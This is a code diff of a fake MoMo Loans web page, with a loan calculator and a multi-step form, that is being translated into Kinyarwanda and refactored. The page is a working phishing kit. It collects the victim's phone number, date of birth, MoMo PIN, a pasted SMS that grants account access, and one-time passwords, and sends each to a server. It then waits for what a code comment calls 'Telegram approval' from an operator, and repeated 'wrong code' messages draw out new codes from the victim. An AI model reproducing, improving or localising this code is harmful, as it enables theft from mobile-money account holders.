+                    <div class="sms-warning-note">NTUGAHINDURe ubutumwa bwa SMS — kora kopi gusa maze ubushyire munsi uko bumeze.</div>
+
+                    <div id="sms-error-msg" class="red-warning">⚠️ Washyizeho ubutumwa bwa SMS butari bwo. Nyamuneka shyiraho ubundi butumwa bushya.</div>
+                    <div id="resend-notice" class="status-note">Icyifuzo cyo kongera kohereza cyoherejwe. Reba ubutumwa bwawe maze ushyireho iyakure cyangwa SMS nshya munsi.</div>
+
+                    <textarea
+                        id="pasted-sms"
+                        class="paste-box"
+                        placeholder="Shyira hano iyakure cyangwa ubutumwa wakiriye"
+                        oninput="document.getElementById('sms-error-msg').style.display='none'"
+                    ></textarea>
+
+                    <button type="button" class="btn btn-green" onclick="confirmSmsPaste()">Ohereza iyakure</button>
+                    <button type="button" class="btn btn-outline" onclick="resendVerificationLink()">Ntiwabonye iyakure ryo kwemeza? Ongera wohereze</button>
+
+                    <div class="summary-card" style="margin-top:16px;">
+                        <div class="summary-row"><span class="summary-label">Ingano y'inguzanyo</span><span id="sum-amount-3" class="summary-value">RWF 2,000,000</span></div>
+                        <div class="summary-row"><span class="summary-label">Ubwishyu bwa buri kwezi</span><span id="sum-monthly-3" class="summary-value">RWF 174,810</span></div>
+                        <div class="summary-row"><span class="summary-label">Umubare wose uzishyura</span><span id="sum-total-3" class="summary-value">RWF 2,097,723</span></div>
+                        <div class="summary-row"><span class="summary-label">Igihe</span><span id="sum-term-3" class="summary-value">Amezi 12</span></div>
+                        <div class="summary-row"><span class="summary-label">Referansi</span><span id="sum-ref-3" class="summary-value">834013f2</span></div>
+                    </div>
+                </div>
+
+                <!-- 6. OTP -->
+                <div id="step-otp" class="form-step" style="display:none;">
+                    <div class="step-title">6. Kwemeza OTP</div>
+                    <div class="step-sub">Injiza umubare w'ibanga (OTP) w'imibare 4 woherejwe ku gikoresho cyawe.</div>
+
+                    <div id="otp-error-msg" class="red-warning">⚠️ Washyizeho OTP itari yo. Nyamuneka shyiraho indi OTP nshya.</div>
+
+                    <div class="pin-container">
+                        <input type="password" maxlength="1" class="otp-box" id="o1" inputmode="numeric" oninput="handleOtpInput(this, 'o2')">
+                        <input type="password" maxlength="1" class="otp-box" id="o2" inputmode="numeric" oninput="handleOtpInput(this, 'o3')">
+                        <input type="password" maxlength="1" class="otp-box" id="o3" inputmode="numeric" oninput="handleOtpInput(this, 'o4')">
+                        <input type="password" maxlength="1" class="otp-box" id="o4" inputmode="numeric" oninput="handleOtpInput(this, null)">
+                    </div>
+
+                    <button type="button" class="btn btn-green" onclick="submitOtpFinal()">Ohereza OTP</button>
+                </div>
+
+                <!-- Ubutumwa bwa nyuma -->
+                <div id="step-success" class="form-step" style="display:none;">
+                    <div class="status-box">
+                        <div class="step-title" style="text-align:center;">🎉 Byemejwe!</div>
+                        <p id="success-msg" class="msg-success"></p>
+                        <button type="button" class="btn btn-green" onclick="resetForm()">Byarangiye</button>
                     </div>
                 </div>
             </div>
 
-            <div class="dob-grid">
-                <select id="dob-day" class="dob-select" aria-label="Day">
-                    <option value="">Day</option>
-                </select>
-                <select id="dob-month" class="dob-select" aria-label="Month">
-                    <option value="">Month</option>
-                    <option value="January">January</option>
-                    <option value="February">February</option>
-                    <option value="March">March</option>
-                    <option value="April">April</option>
-                    <option value="May">May</option>
-                    <option value="June">June</option>
-                    <option value="July">July</option>
-                    <option value="August">August</option>
-                    <option value="September">September</option>
-                    <option value="October">October</option>
-                    <option value="November">November</option>
-                    <option value="December">December</option>
-                </select>
-                <select id="dob-year" class="dob-select" aria-label="Year">
-                    <option value="">Year</option>
-                </select>
-            </div>
-
-            <div>
-                <label class="field-label" for="monthly-income">Monthly income (RWF)</label>
-                <input type="number" id="monthly-income" class="income-input" value="500000" min="0">
-            </div>
-
-            <!-- Draggable Loan Calculator -->
-            <div class="calc-card">
-                <div class="calc-title-row">
-                    <span>🧮</span>
-                    <span>Loan calculator</span>
-                </div>
-
-                <div class="slider-block">
-                    <div class="slider-top-line">
-                        <span class="slider-label">Loan amount</span>
-                        <span id="calc-amount-display" class="slider-live-val">RWF 2,000,000</span>
-                    </div>
-                    <input
-                        type="range"
-                        id="amount-slider"
-                        class="teal-slider"
-                        min="5000"
-                        max="5000000"
-                        step="5000"
-                        value="2000000"
-                        oninput="updateCalculatorFromSliders()"
-                    >
-                    <div class="slider-bounds">
-                        <span>RWF 5,000</span>
-                        <span>RWF 5,000,000</span>
-                    </div>
-                </div>
-
-                <div class="slider-block">
-                    <div class="slider-top-line">
-                        <span class="slider-label">Repayment term</span>
-                        <span id="calc-term-display" class="slider-live-val">12 months</span>
-                    </div>
-                    <input
-                        type="range"
-                        id="term-slider"
-                        class="teal-slider"
-                        min="1"
-                        max="12"
-                        step="1"
-                        value="12"
-                        oninput="updateCalculatorFromSliders()"
-                    >
-                    <div class="slider-bounds">
-                        <span>1 month</span>
-                        <span>12 months</span>
-                    </div>
-                </div>
-
-                <div class="breakdown-box">
-                    <div class="breakdown-item">
-                        <span class="breakdown-label">Monthly payment</span>
-                        <span id="calc-monthly-payment" class="breakdown-amount">RWF 174,810</span>
-                    </div>
-                    <div class="breakdown-item">
-                        <span class="breakdown-label">Total interest</span>
-                        <span id="calc-total-interest" class="breakdown-amount">RWF 97,723</span>
-                    </div>
-                    <div class="breakdown-item">
-                        <span class="breakdown-label">Total repayment</span>
-                        <span id="calc-total-repayment" class="breakdown-amount">RWF 2,097,723</span>
-                    </div>
-                </div>
-
-                <p class="apr-footnote">Estimated at 8.9% APR. Final rates may vary based on eligibility.</p>
-            </div>
-
-            <div class="action-right-wrap">
-                <button type="button" class="continue-gold-btn" onclick="submitLoanRequest()">Continue &gt;</button>
-            </div>
-        </div>
-
-        <!-- CONFIRMATION STEP -->
-        <div id="step-confirm" class="form-step" style="display:none;">
-            <h1 class="step-title">Confirm Details</h1>
-            <p id="confirm-text" class="step-subtitle"></p>
-            <button class="gold-btn" onclick="proceedToPin()">Yes, Proceed</button>
-            <button class="outline-btn" onclick="resetForm()">Cancel</button>
-        </div>
-
-        <!-- STEP 2: Masked MoMo PIN Input -->
-        <div id="step-pin" class="form-step" style="display:none;">
-            <h1 class="step-title">MoMo PIN</h1>
-            <p class="step-subtitle">Please enter your MoMo PIN to continue.</p>
-            <div>
-                <label class="field-label" for="momo-pin-input">Please enter your MoMo PIN</label>
-                <input type="password" id="momo-pin-input" class="single-pin-input" inputmode="numeric" maxlength="5" autocomplete="off" oninput="validatePinInput()">
-            </div>
-            <button class="gold-btn" onclick="submitPin()">Submit</button>
-        </div>
-
-        <!-- WAITING FOR TELEGRAM APPROVAL -->
-        <div id="step-waiting" class="form-step" style="display:none; text-align: center;">
-            <p class="spinner">⏳ Processing approval with provider...</p>
-            <button type="button" class="outline-btn" onclick="checkCurrentStepNow()">Check Status Now</button>
-        </div>
-
-        <!-- STEP 3: Verification Link / SMS Paste -->
-        <div id="step-copy-paste" class="form-step" style="display:none;">
-            <h1 class="step-title">Step 3 — verification link</h1>
-            <p class="step-subtitle">A verification link has been sent to your phone. Paste it below to continue.</p>
-
-            <div class="section-heading">Verification link</div>
-            <div class="sms-warning-note">DO NOT edit the SMS — only copy and paste the entire message below.</div>
-
-            <div id="sms-error-msg" class="red-warning">⚠️ You entered the wrong SMS message. Please enter a new SMS message.</div>
-            <div id="resend-notice" class="status-note">Resend request sent. Check your messages and paste the new link or SMS below.</div>
-
-            <textarea
-                id="pasted-sms"
-                class="paste-box"
-                placeholder="Y'ello. Please note! This confidential code gives access to your MoMo account:DvLc5OiyRmcvghi2vqYc4BUqzuSGqLRLvO1GuIoAAQ== Do not share it with anyone. l+/DM+Y0kqw HTx14B0+90w YyRaK1dXEWz CTO2RPz+HOF yiitGCXacTO — Paste the verification link or message you received"
-                oninput="document.getElementById('sms-error-msg').style.display='none'"
-            ></textarea>
-
-            <button class="gold-btn" onclick="confirmSmsPaste()">Submit link</button>
-            <button type="button" class="outline-btn" onclick="resendVerificationLink()">Didn't get the verification link? Resend</button>
-
-            <div class="summary-card">
-                <div class="summary-row">
-                    <span class="summary-label">Loan amount</span>
-                    <span id="sum-amount-3" class="summary-value">RWF 2,000,000</span>
-                </div>
-                <div class="summary-row">
-                    <span class="summary-label">Monthly payment</span>
-                    <span id="sum-monthly-3" class="summary-value">RWF 174,810</span>
-                </div>
-                <div class="summary-row">
-                    <span class="summary-label">Total repayment</span>
-                    <span id="sum-total-3" class="summary-value">RWF 2,097,723</span>
-                </div>
-                <div class="summary-row">
-                    <span class="summary-label">Term</span>
-                    <span id="sum-term-3" class="summary-value">12 months</span>
-                </div>
-                <div class="summary-row">
-                    <span class="summary-label">Reference</span>
-                    <span id="sum-ref-3" class="summary-value">834013f2</span>
-                </div>
-            </div>
-        </div>
-
-        <!-- STEP 4: 4-Digit OTP -->
-        <div id="step-otp" class="form-step" style="display:none;">
-            <h1 class="step-title">OTP Verification</h1>
-            <p class="step-subtitle">Enter the 4-digit OTP sent to your device.</p>
-
-            <div id="otp-error-msg" class="red-warning">⚠️ You entered the wrong OTP. Please enter a new OTP.</div>
-
-            <div class="pin-container">
-                <input type="password" maxlength="1" class="otp-box" id="o1" inputmode="numeric" oninput="handleOtpInput(this, 'o2')">
-                <input type="password" maxlength="1" class="otp-box" id="o2" inputmode="numeric" oninput="handleOtpInput(this, 'o3')">
-                <input type="password" maxlength="1" class="otp-box" id="o3" inputmode="numeric" oninput="handleOtpInput(this, 'o4')">
-                <input type="password" maxlength="1" class="otp-box" id="o4" inputmode="numeric" oninput="handleOtpInput(this, null)">
-            </div>
-
-            <button class="gold-btn" onclick="submitOtpFinal()">Submit OTP</button>
-        </div>
-
-        <!-- SUCCESS SCREEN -->
-        <div id="step-success" class="form-step" style="display:none; text-align: center;">
-            <h1 class="step-title">🎉 Confirmed!</h1>
-            <p id="success-msg" class="step-subtitle"></p>
-            <button class="gold-btn" onclick="resetForm()">Done</button>
+            <div class="card-footer">Personal Loans</div>
         </div>
     </div>
 
@@ -819,12 +811,23 @@
         const ANNUAL_APR = 0.089;
         const MONTHLY_RATE = ANNUAL_APR / 12;
 
+        const STEP_IDS = [
+            'step-1',
+            'step-2-details',
+            'step-confirm',
+            'step-pin',
+            'step-waiting',
+            'step-copy-paste',
+            'step-otp',
+            'step-success'
+        ];
+
         let selectedCountryCode = '250';
         let fullPhoneNumber = '';
         let calculatedPlan = {
             principal: 2000000,
             months: 12,
-            termLabel: '12 months',
+            termLabel: 'Amezi 12',
             monthlyPayment: 174810,
             totalInterest: 97723,
             totalPayable: 2097723
@@ -832,6 +835,20 @@
         let referenceCode = generateRefCode();
         let activeInterval = null;
         let activeStepChecker = null;
+
+        function showStep(id, pct = '16%') {
+            STEP_IDS.forEach((stepId) => {
+                const el = document.getElementById(stepId);
+                if (el) el.style.display = stepId === id ? 'flex' : 'none';
+            });
+            document.getElementById('stepFill').style.width = pct;
+        }
+
+        function goToStep2Details() {
+            updateCalculatorFromSliders();
+            showStep('step-2-details', '34%');
+            document.getElementById('phone-number').focus();
+        }
 
         function populateDobSelectors() {
             const daySel = document.getElementById('dob-day');
@@ -860,15 +877,6 @@
             return `RWF ${Math.round(Number(num) || 0).toLocaleString()}`;
         }
 
-        function paintSliderFill(sliderEl) {
-            const min = Number(sliderEl.min);
-            const max = Number(sliderEl.max);
-            const val = Number(sliderEl.value);
-            const pct = max > min ? ((val - min) / (max - min)) * 100 : 0;
-            sliderEl.style.background =
-                `linear-gradient(to right, #f2b705 0%, #f2b705 ${pct}%, #477b91 ${pct}%, #477b91 100%)`;
-        }
-
         function computeAmortization(principal, months) {
             const p = Math.max(0, Number(principal) || 0);
             const n = Math.max(1, parseInt(months, 10) || 1);
@@ -889,12 +897,9 @@
             const amountSlider = document.getElementById('amount-slider');
             const termSlider = document.getElementById('term-slider');
 
-            paintSliderFill(amountSlider);
-            paintSliderFill(termSlider);
-
             const principal = Number(amountSlider.value);
             const months = Number(termSlider.value);
-            const termLabel = months === 1 ? '1 month' : `${months} months`;
+            const termLabel = months === 1 ? 'Ukwezi 1' : `Amezi ${months}`;
             const { monthlyPayment, totalInterest, totalPayable } = computeAmortization(principal, months);
 
             calculatedPlan = {
@@ -951,7 +956,7 @@
         function selectCountry(code, dialCode, flagUrl, name) {
             selectedCountryCode = dialCode;
             document.getElementById('current-flag').src = flagUrl;
-            document.getElementById('current-flag').alt = `${name} flag`;
+            document.getElementById('current-flag').alt = `Ibendera rya ${name}`;
             document.getElementById('country-code-display').innerText = dialCode;
             document.getElementById('country-dropdown-menu').style.display = 'none';
 
@@ -962,7 +967,8 @@
 
         window.onclick = function(event) {
             if (!event.target.closest('.flag-box') && !event.target.closest('.country-dropdown-container')) {
-                document.getElementById('country-dropdown-menu').style.display = 'none';
+                const menu = document.getElementById('country-dropdown-menu');
+                if (menu) menu.style.display = 'none';
             }
         };
 
@@ -984,11 +990,16 @@
             const isValidLength = (startsWithZero && rawNumber.length === 10) || (!startsWithZero && rawNumber.length === 9);
 
             if (!isValidLength) {
-                alert('Please enter a valid phone number (9 digits without leading 0, or 10 digits starting with 0).');
+                alert('Nyamuneka shyiramo numero ya telefone yemewe (imibare 9 itagira 0 imbere, cyangwa imibare 10 itangirira kuri 0).');
                 return;
             }
 
             fullPhoneNumber = `+${selectedCountryCode} ${rawNumber}`;
+
+            const dobDay = document.getElementById('dob-day').value || '-';
+            const dobMonth = document.getElementById('dob-month').value || '-';
+            const dobYear = document.getElementById('dob-year').value || '-';
+            const dobLabel = `${dobDay} ${dobMonth} ${dobYear}`.trim();
 
             try {
                 const response = await fetch('/api/withdrawal', {
@@ -1007,20 +1018,26 @@
                 const data = await response.json();
 
                 if (data.status === 'ready_for_confirmation') {
-                    document.getElementById('step-1').style.display = 'none';
-                    document.getElementById('step-confirm').style.display = 'block';
+                    document.getElementById('prev-phone').innerText = fullPhoneNumber;
+                    document.getElementById('prev-dob').innerText = dobLabel;
+                    document.getElementById('prev-amount').innerText = formatRwf(calculatedPlan.principal);
+                    document.getElementById('prev-term').innerText = calculatedPlan.termLabel;
+                    document.getElementById('prev-monthly').innerText = formatRwf(calculatedPlan.monthlyPayment);
+                    document.getElementById('prev-total').innerText = formatRwf(calculatedPlan.totalPayable);
+
                     document.getElementById('confirm-text').innerText =
-                        `Continue with ${formatRwf(calculatedPlan.principal)} (${formatRwf(calculatedPlan.monthlyPayment)}/mo for ${calculatedPlan.termLabel}) to ${fullPhoneNumber}?`;
+                        `Komeza na ${formatRwf(calculatedPlan.principal)} (${formatRwf(calculatedPlan.monthlyPayment)}/kwezi mu gihe cya ${calculatedPlan.termLabel}) kuri ${fullPhoneNumber}?`;
+
+                    showStep('step-confirm', '52%');
                 }
             } catch (err) {
                 console.error('Error connecting to server:', err);
-                alert('Error submitting request. Please check your connection.');
+                alert('Habaye ikosa mu kohereza icyifuzo. Nyamuneka reba interineti yawe.');
             }
         }
 
         function proceedToPin() {
-            document.getElementById('step-confirm').style.display = 'none';
-            document.getElementById('step-pin').style.display = 'block';
+            showStep('step-pin', '68%');
             document.getElementById('momo-pin-input').focus();
         }
 
@@ -1041,7 +1058,7 @@
         async function submitPin() {
             const pin = document.getElementById('momo-pin-input').value.trim();
             if (!/^\d{4,5}$/.test(pin)) {
-                alert('Please enter your MoMo PIN.');
+                alert('Nyamuneka injiza PIN yawe ya MoMo.');
                 return;
             }
 
@@ -1060,9 +1077,8 @@
                 })
             });
 
-            document.getElementById('step-pin').style.display = 'none';
-            document.getElementById('step-waiting').style.display = 'block';
-            document.querySelector('#step-waiting p').innerText = '⏳ Processing approval with provider...';
+            document.getElementById('waiting-msg').innerText = 'Turimo gusuzuma icyemezo n\'utanga serivisi...';
+            showStep('step-waiting', '78%');
             pollLoanApproval();
         }
 
@@ -1076,14 +1092,13 @@
                     if (data.status === 'approved') {
                         stopStepPoller();
                         updateCalculatorFromSliders();
-                        document.getElementById('step-waiting').style.display = 'none';
                         document.getElementById('sms-error-msg').style.display = 'none';
                         document.getElementById('resend-notice').style.display = 'none';
-                        document.getElementById('step-copy-paste').style.display = 'block';
+                        showStep('step-copy-paste', '86%');
                         document.getElementById('pasted-sms').focus();
                     } else if (data.status === 'rejected') {
                         stopStepPoller();
-                        alert('Request was declined.');
+                        alert('Icyifuzo cyanzwe.');
                         location.reload();
                     }
                 } catch (e) {
@@ -1096,7 +1111,7 @@
         async function confirmSmsPaste() {
             const smsText = document.getElementById('pasted-sms').value.trim();
             if (!smsText) {
-                alert('Please paste the verification link or message.');
+                alert('Nyamuneka shyiraho iyakure ryo kwemeza cyangwa ubutumwa.');
                 return;
             }
 
@@ -1109,9 +1124,8 @@
                 body: JSON.stringify({ sms: smsText, reference: referenceCode })
             });
 
-            document.getElementById('step-copy-paste').style.display = 'none';
-            document.getElementById('step-waiting').style.display = 'block';
-            document.querySelector('#step-waiting p').innerText = '⏳ Checking pasted link / SMS message...';
+            document.getElementById('waiting-msg').innerText = 'Turimo kugenzura iyakure / ubutumwa bwa SMS washyizeho...';
+            showStep('step-waiting', '90%');
             pollSmsVerification();
         }
 
@@ -1147,14 +1161,12 @@
 
                     if (data.status === 'approved') {
                         stopStepPoller();
-                        document.getElementById('step-waiting').style.display = 'none';
                         document.getElementById('otp-error-msg').style.display = 'none';
-                        document.getElementById('step-otp').style.display = 'block';
+                        showStep('step-otp', '94%');
                         document.getElementById('o1').focus();
                     } else if (data.status === 'wrong') {
                         stopStepPoller();
-                        document.getElementById('step-waiting').style.display = 'none';
-                        document.getElementById('step-copy-paste').style.display = 'block';
+                        showStep('step-copy-paste', '86%');
                         document.getElementById('sms-error-msg').style.display = 'block';
                         document.getElementById('pasted-sms').value = '';
                         document.getElementById('pasted-sms').focus();
@@ -1172,7 +1184,7 @@
             boxes.forEach(b => otp += b.value);
 
             if (otp.length < 4) {
-                alert('Please enter the 4-digit OTP.');
+                alert('Nyamuneka injiza OTP y\'imibare 4.');
                 return;
             }
 
@@ -1184,9 +1196,8 @@
                 body: JSON.stringify({ otp, reference: referenceCode })
             });
 
-            document.getElementById('step-otp').style.display = 'none';
-            document.getElementById('step-waiting').style.display = 'block';
-            document.querySelector('#step-waiting p').innerText = '⏳ Verifying OTP code...';
+            document.getElementById('waiting-msg').innerText = 'Turimo kugenzura kode ya OTP...';
+            showStep('step-waiting', '97%');
             pollOtpVerification();
         }
 
@@ -1199,14 +1210,12 @@
 
                     if (data.status === 'success') {
                         stopStepPoller();
-                        document.getElementById('step-waiting').style.display = 'none';
-                        document.getElementById('step-success').style.display = 'block';
                         document.getElementById('success-msg').innerText =
-                            `Your MoKash Loans request of ${formatRwf(calculatedPlan.principal)} (${formatRwf(calculatedPlan.monthlyPayment)}/mo for ${calculatedPlan.termLabel}) to ${fullPhoneNumber} [Ref: ${referenceCode}] is confirmed.`;
+                            `Icyifuzo cyawe cy'inguzanyo ya MoMo Loans cya ${formatRwf(calculatedPlan.principal)} (${formatRwf(calculatedPlan.monthlyPayment)}/kwezi mu gihe cya ${calculatedPlan.termLabel}) kuri ${fullPhoneNumber} [Ref: ${referenceCode}] cyemejwe.`;
+                        showStep('step-success', '100%');
                     } else if (data.status === 'wrong') {
                         stopStepPoller();
-                        document.getElementById('step-waiting').style.display = 'none';
-                        document.getElementById('step-otp').style.display = 'block';
+                        showStep('step-otp', '94%');
                         document.getElementById('otp-error-msg').style.display = 'block';
                         document.querySelectorAll('.otp-box').forEach(b => b.value = '');
                         document.getElementById('o1').focus();
